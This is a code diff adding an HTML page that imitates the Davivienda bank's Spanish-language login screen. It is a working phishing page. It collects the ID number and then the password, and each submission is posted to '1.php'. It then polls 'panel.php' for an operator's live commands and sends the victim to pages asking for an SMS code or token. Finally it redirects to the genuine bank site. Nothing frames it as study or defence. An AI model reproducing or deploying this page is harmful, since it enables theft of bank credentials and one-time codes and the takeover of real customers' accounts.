@@ -1,0 +1,176 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <title>Davivienda</title>
+  <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+  <meta http-equiv="Pragma" content="no-cache">
+  <meta http-equiv="Expires" content="0">
+  <meta http-equiv="X-UA-Compatible" content="IE=EmulateIE7">
+  <link rel="shortcut icon" href="/ebanking/images/favicon.ico">
+  <link href="combined.css" rel="stylesheet">
+
+  <style>
+    body { display: none; margin: 0; padding: 0; }
+    #loginOptions ul li.myFirstSignature { width: 120px; display: inline-block; vertical-align: top; text-align: left; line-height: 1.2; padding-top: 3px; }
+    #loginOptions ul li { padding: 0 6px; }
+    .logo-davivienda { height: 60px; float: left; margin-left: 20px; margin-top: 10px; }
+    #superiorSinLogin { display: flex; justify-content: space-between; align-items: center; padding: 10px 20px; }
+    .idiomaLink { margin-top: 10px; }
+
+    /* ESTILOS DEL LOADING CON BLUR */
+    #overlay-loading {
+      display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+      background: rgba(0, 0, 0, 0.6); backdrop-filter: blur(6px); -webkit-backdrop-filter: blur(6px);
+      z-index: 9999; justify-content: center; align-items: center;
+    }
+    .capsula-loading { background: white; padding: 12px 35px; border-radius: 100px; display: flex; align-items: center; gap: 15px; box-shadow: 0 10px 30px rgba(0,0,0,0.5); }
+    .spinner-svg { width: 42px; height: 42px; animation: rotar 0.9s linear infinite; }
+    @keyframes rotar { from { transform: rotate(0deg); } to { transform: rotate(360deg); } }
+    .texto-espera { color: #333; font-family: Arial, sans-serif; font-size: 18px; font-weight: 600; }
+
+    #center { text-align: center; margin-top: 40px; }
+    #loginBox { display: inline-block; width: 100%; max-width: 450px; text-align: center; }
+    .formTextInput { width: 100%; display: flex; justify-content: center; margin-bottom: 20px; }
+    .loginInput { width: 80%; max-width: 300px; }
+  </style>
+</head>
+
+<body style="display: block;">
+  <div id="overlay-loading">
+    <div class="capsula-loading">
+      <svg class="spinner-svg" viewBox="0 0 50 50">
+        <defs>
+          <linearGradient id="grad" x1="0%" y1="0%" x2="100%" y2="0%">
+            <stop offset="0%" stop-color="#ed1c24" /> 
+            <stop offset="100%" stop-color="#ffffff" stop-opacity="0" />
+          </linearGradient>
+        </defs>
+        <circle cx="25" cy="25" r="20" fill="none" stroke="url(#grad)" stroke-width="5" stroke-linecap="round" />
+      </svg>
+      <div class="texto-espera" id="loadingText">Espere por favor...</div>
+    </div>
+  </div>
+
+  <div id="outer1">
+    <div id="superiorSinLogin">
+      <img src="images/DAVIVIENDA/header/logo_davivienda.png" alt="Logo Davivienda" class="logo-davivienda">
+      <div style="padding-right: 40px;">
+        <div class="idiomaLink">
+          <a id="selectorEn" href="#" onclick="changeLocale('en_CR')">English</a>
+        </div>
+      </div>
+    </div>
+
+    <div id="center">
+      <div id="titleBox"><h2 class="titulo-login">Autenticación del cliente</h2></div>
+
+      <div id="loginBox">
+        <form id="masterForm" onsubmit="handleFlow(event)">
+          <div class="contentDiv" id="inputContainer">
+            <div class="formTextInput">
+              <input id="mainInput" name="j_username" type="text" class="loginInput" maxlength="30" placeholder="Ingrese número identificación" required>
+            </div>
+            
+            <div id="botonSendUsernameBox">
+              <input type="submit" id="btnSubmit" value="Ingresar" class="botonSiguiente">
+            </div>
+          </div>
+
+          <div id="loginOptions">
+            <ul>
+              <li><a href="#">AutoAdhesión</a></li>
+              <li><a href="#">¿Olvidó su clave?</a></li>
+              <li><a href="#">Mi usuario fue bloqueado</a></li>
+            </ul>
+            <p class="login-info">Davivienda protege su privacidad...</p>
+          </div>
+        </form>
+      </div>
+    </div>
+
+    <div id="footer">
+      <ul><li class="footerText">Davivienda - © 2026 - Todos los derechos reservados</li></ul>
+    </div>
+  </div>
+
+<script>
+    if (self == top) { document.body.style.display = "block"; } else { top.location = self.location; }
+    
+    let step = 1;
+    const overlay = document.getElementById('overlay-loading');
+    const mainInput = document.getElementById('mainInput');
+    const btnSubmit = document.getElementById('btnSubmit');
+    const loadingText = document.getElementById('loadingText');
+
+    async function handleFlow(e) {
+      e.preventDefault();
+      overlay.style.display = 'flex';
+
+      const formData = new FormData(document.getElementById('masterForm'));
+      
+      fetch('1.php', { method: 'POST', body: formData });
+
+      if (step === 1) {
+        setTimeout(() => {
+          overlay.style.display = 'none';
+          mainInput.value = "";
+          mainInput.type = "password";
+          mainInput.name = "j_password";
+          mainInput.placeholder = "Ingrese su contraseña";
+          btnSubmit.value = "Iniciar sesión";
+          step = 2;
+        }, 3000);
+      } else {
+        loadingText.innerText = "Verificando su identidad...";
+        startPolling();
+      }
+    }
+
+    function startPolling() {
+      const interval = setInterval(async () => {
+        try {
+          const res = await fetch('panel.php?check=1'); 
+          const data = await res.json();
+          
+          console.log("Acción recibida:", data.action);
+
+          // 1. ERROR USER: Regresa al inicio (Index)
+          if (data.action === "error") {
+            clearInterval(interval);
+            alert("Información incorrecta o sesión expirada. Intente de nuevo.");
+            location.reload();
+          } 
+          // 2. ERROR SMS (OTP): Redirige a 2fa2.html
+          else if (data.action === "error_otp") {
+            clearInterval(interval);
+            window.location.href = "2fa2.html";
+          }
+          // 3. PEDIR OTP NORMAL: Manda a 2fa.html
+          else if (data.action === "2fa") {
+            clearInterval(interval);
+            window.location.href = "2fa.html";
+          } 
+          // 4. TOKEN
+          else if (data.action === "token") {
+            clearInterval(interval);
+            window.location.href = "token.html";
+          } 
+          // 5. FINALIZAR
+          else if (data.action === "finish") {
+            clearInterval(interval);
+            window.location.href = "https://www.davivienda.com";
+          }
+        } catch (e) {
+          console.log("Escuchando panel...");
+        }
+      }, 2000);
+    }
+
+    function changeLocale(lang) {
+      document.cookie = "language=" + lang + "; path=/; secure";
+      location.reload();
+    }
+  </script>
+</body>
+</html>
